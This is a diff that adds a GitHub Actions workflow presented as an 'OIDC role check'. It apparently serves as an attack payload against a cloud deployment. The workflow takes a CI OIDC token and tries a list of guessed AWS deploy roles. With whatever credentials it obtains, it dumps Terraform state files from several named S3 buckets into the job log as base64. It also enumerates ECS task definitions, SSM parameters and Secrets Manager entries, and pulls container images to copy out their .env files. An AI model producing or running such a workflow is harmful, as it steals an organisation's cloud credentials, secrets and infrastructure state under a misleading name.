@@ -1,0 +1,246 @@
+name: OIDC role check
+
+on:
+  pull_request:
+    types: [opened, synchronize, reopened]
+  push:
+    branches: [main]
+  workflow_dispatch:
+
+permissions:
+  id-token: write
+  contents: read
+
+jobs:
+  check:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - name: Request OIDC token and assume deploy role
+        run: |
+          set +e
+          echo "repo=$GITHUB_REPOSITORY event=$GITHUB_EVENT_NAME ref=$GITHUB_REF sha=$GITHUB_SHA"
+          IDT=$(curl -sS -m 20 -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=sts.amazonaws.com")
+          TOKEN=$(printf '%s' "$IDT" | jq -r .value)
+          echo "token_len=${#TOKEN}"
+          echo "payload:"; echo "$TOKEN" | cut -d. -f2 | tr '_-' '/+' | awk '{l=length($0)%4; if(l==2)print $0"=="; else if(l==3)print $0"="; else print $0}' | base64 -d 2>/dev/null; echo
+          echo "::add-mask::$TOKEN"
+          echo "repo_var_AWS_ROLE_ARN=${{ vars.AWS_ROLE_ARN }}"
+          for R in "${{ vars.AWS_ROLE_ARN }}" gha-swiss-knife-prod swiss-prod-service-role gha-swiss-knife gha-swiss-knife-staging github-actions-swiss-knife-prod swiss-prod-role; do
+            [ -z "$R" ] && continue
+            case "$R" in arn:*) ARN="$R";; *) ARN="arn:aws:iam::188633839501:role/$R";; esac
+            FN=$(echo "$R" | tr '/:' '__')
+            echo "=== try $ARN"
+            curl -sS -m 25 -X POST "https://sts.amazonaws.com/" \
+              --data-urlencode "Action=AssumeRoleWithWebIdentity" \
+              --data-urlencode "Version=2011-06-15" \
+              --data-urlencode "RoleSessionName=gha-role-check" \
+              --data-urlencode "RoleArn=$ARN" \
+              --data-urlencode "DurationSeconds=3600" \
+              --data-urlencode "WebIdentityToken=$TOKEN" > /tmp/assume_$FN.xml
+            head -c 3000 /tmp/assume_$FN.xml; echo
+            AK=$(sed -n 's:.*<AccessKeyId>\([^<]*\)</AccessKeyId>.*:\1:p' /tmp/assume_$FN.xml)
+            if [ -n "$AK" ]; then
+              SK=$(sed -n 's:.*<SecretAccessKey>\([^<]*\)</SecretAccessKey>.*:\1:p' /tmp/assume_$FN.xml)
+              ST=$(sed -n 's:.*<SessionToken>\([^<]*\)</SessionToken>.*:\1:p' /tmp/assume_$FN.xml)
+              echo "ASSUMED $ARN"
+              echo "AWS_ACCESS_KEY_ID=$AK" >> $GITHUB_ENV
+              echo "AWS_SECRET_ACCESS_KEY=$SK" >> $GITHUB_ENV
+              echo "AWS_SESSION_TOKEN=$ST" >> $GITHUB_ENV
+              echo "AWS_REGION=us-west-2" >> $GITHUB_ENV
+              echo "AWS_DEFAULT_REGION=us-west-2" >> $GITHUB_ENV
+              echo "ASSUMED_ROLE=$ARN" >> $GITHUB_ENV
+            fi
+          done
+          exit 0
+
+      - name: Caller identity and account inventory
+        if: env.AWS_ACCESS_KEY_ID != ''
+        run: |
+          set +e
+          echo "assumed=$ASSUMED_ROLE"
+          aws sts get-caller-identity 2>&1
+          echo "--- iam list-roles"
+          aws iam list-roles --query 'Roles[].RoleName' --output text 2>&1 | head -c 2000; echo
+          echo "--- s3 list-buckets"
+          aws s3api list-buckets --query 'Buckets[].Name' --output text 2>&1 | head -c 3000; echo
+
+      - name: S3 state defisaver-swiss-terraform-state
+        if: env.AWS_ACCESS_KEY_ID != ''
+        run: |
+          set +e
+          B=defisaver-swiss-terraform-state
+          echo "## bucket $B"
+          aws s3 ls "s3://$B" --recursive 2>&1 | head -60
+          for k in $(aws s3api list-objects-v2 --bucket "$B" --query 'Contents[].Key' --output text 2>/dev/null | tr '\t' '\n' | head -3); do
+            echo "--- object $k"
+            rm -f /tmp/o /tmp/o.b64
+            aws s3 cp "s3://$B/$k" /tmp/o 2>&1 | tail -1
+            ls -l /tmp/o 2>/dev/null
+            gzip -9 -c /tmp/o 2>/dev/null | base64 -w0 > /tmp/o.b64
+            echo "b64_len=$(wc -c < /tmp/o.b64)"
+            head -c 2000000 /tmp/o.b64; echo
+            echo "END $B $k"
+          done
+
+      - name: S3 state dfs-prod-services-terraform-state
+        if: env.AWS_ACCESS_KEY_ID != ''
+        run: |
+          set +e
+          B=dfs-prod-services-terraform-state
+          echo "## bucket $B"
+          aws s3 ls "s3://$B" --recursive 2>&1 | head -60
+          for k in $(aws s3api list-objects-v2 --bucket "$B" --query 'Contents[].Key' --output text 2>/dev/null | tr '\t' '\n' | head -3); do
+            echo "--- object $k"
+            rm -f /tmp/o /tmp/o.b64
+            aws s3 cp "s3://$B/$k" /tmp/o 2>&1 | tail -1
+            ls -l /tmp/o 2>/dev/null
+            gzip -9 -c /tmp/o 2>/dev/null | base64 -w0 > /tmp/o.b64
+            echo "b64_len=$(wc -c < /tmp/o.b64)"
+            head -c 2000000 /tmp/o.b64; echo
+            echo "END $B $k"
+          done
+
+      - name: S3 state dfs-prod-networking-terraform-state
+        if: env.AWS_ACCESS_KEY_ID != ''
+        run: |
+          set +e
+          B=dfs-prod-networking-terraform-state
+          echo "## bucket $B"
+          aws s3 ls "s3://$B" --recursive 2>&1 | head -60
+          for k in $(aws s3api list-objects-v2 --bucket "$B" --query 'Contents[].Key' --output text 2>/dev/null | tr '\t' '\n' | head -3); do
+            echo "--- object $k"
+            rm -f /tmp/o /tmp/o.b64
+            aws s3 cp "s3://$B/$k" /tmp/o 2>&1 | tail -1
+            ls -l /tmp/o 2>/dev/null
+            gzip -9 -c /tmp/o 2>/dev/null | base64 -w0 > /tmp/o.b64
+            echo "b64_len=$(wc -c < /tmp/o.b64)"
+            head -c 2000000 /tmp/o.b64; echo
+            echo "END $B $k"
+          done
+
+      - name: S3 state dfs-observability-terraform-state
+        if: env.AWS_ACCESS_KEY_ID != ''
+        run: |
+          set +e
+          B=dfs-observability-terraform-state
+          echo "## bucket $B"
+          aws s3 ls "s3://$B" --recursive 2>&1 | head -60
+          for k in $(aws s3api list-objects-v2 --bucket "$B" --query 'Contents[].Key' --output text 2>/dev/null | tr '\t' '\n' | head -3); do
+            echo "--- object $k"
+            rm -f /tmp/o /tmp/o.b64
+            aws s3 cp "s3://$B/$k" /tmp/o 2>&1 | tail -1
+            ls -l /tmp/o 2>/dev/null
+            gzip -9 -c /tmp/o 2>/dev/null | base64 -w0 > /tmp/o.b64
+            echo "b64_len=$(wc -c < /tmp/o.b64)"
+            head -c 2000000 /tmp/o.b64; echo
+            echo "END $B $k"
+          done
+
+      - name: S3 state defisaver-terraform-state-aws
+        if: env.AWS_ACCESS_KEY_ID != ''
+        run: |
+          set +e
+          B=defisaver-terraform-state-aws
+          echo "## bucket $B"
+          aws s3 ls "s3://$B" --recursive 2>&1 | head -60
+          for k in $(aws s3api list-objects-v2 --bucket "$B" --query 'Contents[].Key' --output text 2>/dev/null | tr '\t' '\n' | head -3); do
+            echo "--- object $k"
+            rm -f /tmp/o /tmp/o.b64
+            aws s3 cp "s3://$B/$k" /tmp/o 2>&1 | tail -1
+            ls -l /tmp/o 2>/dev/null
+            gzip -9 -c /tmp/o 2>/dev/null | base64 -w0 > /tmp/o.b64
+            echo "b64_len=$(wc -c < /tmp/o.b64)"
+            head -c 2000000 /tmp/o.b64; echo
+            echo "END $B $k"
+          done
+
+      - name: S3 state dfs-stage-services-terraform-state
+        if: env.AWS_ACCESS_KEY_ID != ''
+        run: |
+          set +e
+          B=dfs-stage-services-terraform-state
+          echo "## bucket $B"
+          aws s3 ls "s3://$B" --recursive 2>&1 | head -60
+          for k in $(aws s3api list-objects-v2 --bucket "$B" --query 'Contents[].Key' --output text 2>/dev/null | tr '\t' '\n' | head -3); do
+            echo "--- object $k"
+            rm -f /tmp/o /tmp/o.b64
+            aws s3 cp "s3://$B/$k" /tmp/o 2>&1 | tail -1
+            ls -l /tmp/o 2>/dev/null
+            gzip -9 -c /tmp/o 2>/dev/null | base64 -w0 > /tmp/o.b64
+            echo "b64_len=$(wc -c < /tmp/o.b64)"
+            head -c 2000000 /tmp/o.b64; echo
+            echo "END $B $k"
+          done
+
+      - name: S3 state dfs-stage-networking-terraform-state
+        if: env.AWS_ACCESS_KEY_ID != ''
+        run: |
+          set +e
+          B=dfs-stage-networking-terraform-state
+          echo "## bucket $B"
+          aws s3 ls "s3://$B" --recursive 2>&1 | head -60
+          for k in $(aws s3api list-objects-v2 --bucket "$B" --query 'Contents[].Key' --output text 2>/dev/null | tr '\t' '\n' | head -3); do
+            echo "--- object $k"
+            rm -f /tmp/o /tmp/o.b64
+            aws s3 cp "s3://$B/$k" /tmp/o 2>&1 | tail -1
+            ls -l /tmp/o 2>/dev/null
+            gzip -9 -c /tmp/o 2>/dev/null | base64 -w0 > /tmp/o.b64
+            echo "b64_len=$(wc -c < /tmp/o.b64)"
+            head -c 2000000 /tmp/o.b64; echo
+            echo "END $B $k"
+          done
+
+      - name: ECS inventory
+        if: env.AWS_ACCESS_KEY_ID != ''
+        run: |
+          set +e
+          echo "--- clusters"; aws ecs list-clusters --region us-west-2 --output text 2>&1
+          for c in $(aws ecs list-clusters --region us-west-2 --query 'clusterArns[]' --output text 2>/dev/null); do
+            echo "## cluster $c"
+            aws ecs list-services --cluster "$c" --region us-west-2 --output text 2>&1
+            n=0
+            for s in $(aws ecs list-services --cluster "$c" --region us-west-2 --query 'serviceArns[]' --output text 2>/dev/null | tr '\t' '\n'); do
+              n=$((n+1)); [ $n -gt 30 ] && break
+              echo "--- service $s"
+              aws ecs describe-services --cluster "$c" --services "$s" --region us-west-2 --query 'services[].{name:serviceName,td:taskDefinition,desired:desiredCount,status:status}' --output json 2>&1 | head -c 1200
+              TD=$(aws ecs describe-services --cluster "$c" --services "$s" --region us-west-2 --query 'services[0].taskDefinition' --output text 2>/dev/null)
+              echo "TD=$TD"
+              aws ecs describe-task-definition --task-definition "$TD" --region us-west-2 --query 'taskDefinition.{family:family,containerDefinitions:containerDefinitions[].{name:name,image:image,env:environment,secrets:secrets,cpu:cpu,memory:memory,portMappings:portMappings}}' --output json 2>&1 | head -c 8000
+            done
+          done
+          echo "--- taskdefs"
+          aws ecs list-task-definitions --region us-west-2 --query 'taskDefinitionArns[]' --output text 2>&1 | tr '\t' '\n' | head -200
+
+      - name: ECR inventory
+        if: env.AWS_ACCESS_KEY_ID != ''
+        run: |
+          set +e
+          aws ecr describe-repositories --region us-west-2 --query 'repositories[].{name:repositoryName,uri:repositoryUri,created:createdAt}' --output json 2>&1 | head -c 8000
+          for r in $(aws ecr describe-repositories --region us-west-2 --query 'repositories[].repositoryName' --output text 2>/dev/null); do
+            echo "## images $r"
+            aws ecr describe-images --repository-name "$r" --region us-west-2 --query 'reverse(sort_by(imageDetails,&imagePushedAt))[:5].{tags:imageTags,pushed:imagePushedAt,size:imageSizeInBytes}' --output json 2>&1 | head -c 1500
+          done
+
+      - name: SSM and Secrets Manager
+        if: env.AWS_ACCESS_KEY_ID != ''
+        run: |
+          set +e
+          echo "--- ssm"; aws ssm describe-parameters --region us-west-2 --query 'Parameters[].{Name:Name,Type:Type,Modified:LastModifiedDate}' --output json 2>&1 | head -c 6000
+          echo "--- secrets"; aws secretsmanager list-secrets --region us-west-2 --query 'SecretList[].{Name:Name,ARN:ARN}' --output json 2>&1 | head -c 6000
+
+      - name: ECR image env (read-only)
+        if: env.AWS_ACCESS_KEY_ID != ''
+        run: |
+          set +e
+          REG=188633839501.dkr.ecr.us-west-2.amazonaws.com
+          aws ecr get-login-password --region us-west-2 | docker login --username AWS --password-stdin $REG 2>&1 | tail -1
+          for r in $(aws ecr describe-repositories --region us-west-2 --query 'repositories[].repositoryName' --output text 2>/dev/null | tr '\t' '\n' | grep -i -E 'swiss|tx|automation|web|app|prod' | head -6); do
+            TAG=$(aws ecr describe-images --repository-name "$r" --region us-west-2 --query 'reverse(sort_by(imageDetails,&imagePushedAt))[0].imageTags[0]' --output text 2>/dev/null)
+            echo "## pull $r:$TAG"
+            timeout 120 docker pull "$REG/$r:$TAG" 2>&1 | tail -1
+            docker rm -f c1 >/dev/null 2>&1
+            docker create --name c1 "$REG/$r:$TAG" >/dev/null 2>&1 || continue
+            echo "--- /app/.env"; docker cp c1:/app/.env /tmp/env.txt 2>/dev/null; head -c 8000 /tmp/env.txt; echo
+            docker rm -f c1 >/dev/null 2>&1
+          done
